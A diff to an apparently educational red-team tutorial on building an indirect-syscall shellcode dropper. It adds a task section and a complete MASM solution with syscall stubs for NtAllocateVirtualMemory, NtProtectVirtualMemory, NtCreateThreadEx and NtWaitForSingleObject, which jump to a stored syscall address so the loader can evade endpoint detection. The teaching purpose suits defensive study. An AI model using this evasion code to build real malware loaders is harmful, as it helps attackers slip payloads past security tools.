@@ -40,7 +40,7 @@ To get a better understanding of the code template, let's go through it step by 
 
 
 ### Header File
-Like the direct syscall and indirect syscall droppers from the previous chapters, we **no longer ask ntdll.dll** for the function definition of the native APIs we use. But we still want to use the native functions, so we need to define or **directly implement** the structure for all four native functions in a header file. In this case, the header file should be called **syscalls.h**.Additionally, if you look at the code for `syscalls.h` from this indirect syscall dropper, you will see that an addtional structure is defined for `LDR_MODULE`. 
+Like the direct syscall and indirect syscall droppers from the previous chapters, we **no longer ask ntdll.dll** for the function definition of the native APIs we use. But we still want to use the native functions, so we need to define or **directly implement** the structure for all four native functions in a header file. In this case, the header file should be called **syscalls.h**. Additionally, if you look at the code for `syscalls.h` from this indirect syscall dropper, you will see that an addtional structure is defined for `LDR_MODULE`. 
 
 #### Task
 The code for **syscalls.h** is already completed, but the **file does not currently exist** in the syscall poc folder, your **task** is to add a new header file called syscalls.h and implement the required code. The code for the syscalls.h file can be found in the code section below. You will also need to include the `syscalls.h` header file in the main code. 
@@ -146,6 +146,70 @@ extern "C" {         // This is to ensure that the names of the functions are no
 
 
 
+
+### Assembly Instructions
+As in the direct syscall dropper, we do not want to ask ntdll.dll for the syscall stub or the content or code of the syscall stub (assembly instructions ``mov r10, rcx``, ``mov eax, SSN`` etc.) of the native functions we use, instead we have to implement the necessary assembly code in the assembly itself.
+
+#### Task 
+Also in this case, instead of using a tool to create the necessary assembly instructions, for the best learning experience we will **manually implement** the **assembly code** also in this indirect syscall poc. To do this, you will find a file called ``syscalls.asm`` in the indirect syscall dropper poc directory, which contains some of the required assembler code. 
+
+It is **your task** to **add** the ``syscalls.asm`` file as a resource (existing item) to the indirect syscall dropper project and **complete the assembler code and C code** for the other three missing native APIs ``NtProtectVirtualMemory``, ``NtCreateThreadEx`` and ``NtWaitForSingleObject``.
+
+
+If you are unable to complete the assembly code at this time, you can use the assembly code from the solution and paste it into the ``syscalls.asm`` file in the **indirect syscall dropper poc**.
+<details>
+    <summary>Solution</summary>
+
+```asm
+
+.data
+	SSN DWORD 000h
+	syscallInstr QWORD 0h
+
+.code
+
+	PrepareSSN proc
+					mov SSN, ecx
+					ret
+	PrepareSSN endp
+
+	PrepareSyscallInst proc
+			mov syscallInstr, rcx
+			ret
+	PrepareSyscallInst endp
+
+	NtAllocateVirtualMemory proc
+					mov r10, rcx
+					mov eax, SSN
+					jmp	qword ptr syscallInstr
+					ret
+	NtAllocateVirtualMemory endp
+
+	NtProtectVirtualMemory proc
+					mov r10, rcx
+					mov eax, SSN
+					jmp	qword ptr syscallInstr
+					ret
+	NtProtectVirtualMemory endp
+
+	NtCreateThreadEx proc
+					mov r10, rcx
+					mov eax, SSN
+					jmp	qword ptr syscallInstr
+					ret
+	NtCreateThreadEx endp
+
+	NtWaitForSingleObject proc
+					mov r10, rcx
+					mov eax, SSN
+					jmp	qword ptr syscallInstr
+					ret
+	NtWaitForSingleObject endp
+
+end
+```
+    
+</details>
 
 
 
